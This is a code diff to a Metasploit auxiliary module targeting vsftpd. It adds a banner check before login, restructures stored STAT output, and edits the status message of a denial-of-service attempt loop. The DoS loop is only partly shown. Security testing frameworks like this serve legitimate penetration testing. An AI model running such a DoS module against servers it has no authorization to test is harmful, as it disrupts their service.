@@ -47,11 +47,27 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def check
-    # attempt to connect
+    # Attempt to connect
+    begin
+      connect(true, false)
+    rescue Rex::ConnectionRefused
+      report_host(host: rhost)
+      return Exploit::CheckCode::Unknown('Connection refused by the target')
+    rescue Rex::ConnectionTimeout
+      report_host(host: rhost)
+      return Exploit::CheckCode::Unknown('Connection timed out')
+    end
+
+    unless banner&.downcase&.include?('vsftpd')
+      disconnect
+      return Exploit::CheckCode::Safe("Does not appear to be VSFTPD (banner: #{banner.to_s.strip})")
+    end
+    disconnect
+
+    # Attempt to login
     begin
       return Exploit::CheckCode::Unknown('Failed to connect or authenticate via FTP') unless connect_login
     rescue Rex::ConnectionRefused
-      report_host(host: rhost)
       return Exploit::CheckCode::Unknown('Connection refused by the target')
     rescue Rex::ConnectionTimeout
       report_host(host: rhost)
@@ -87,7 +103,7 @@ class MetasploitModule < Msf::Auxiliary
       port: rport,
       proto: 'tcp',
       type: 'ftp.cmd.stat',
-      data: stat_output.strip
+      data: { output: stat_output.strip }
     )
 
     # check if version was found
@@ -119,7 +135,7 @@ class MetasploitModule < Msf::Auxiliary
         print_error("Reached #{max} attempts without DoS")
         break
       end
-      print_status("Attempt: #{attempts}")
+      print_status("Attempt #{attempts}/#{max}")
 
       connect_login
       10.times do
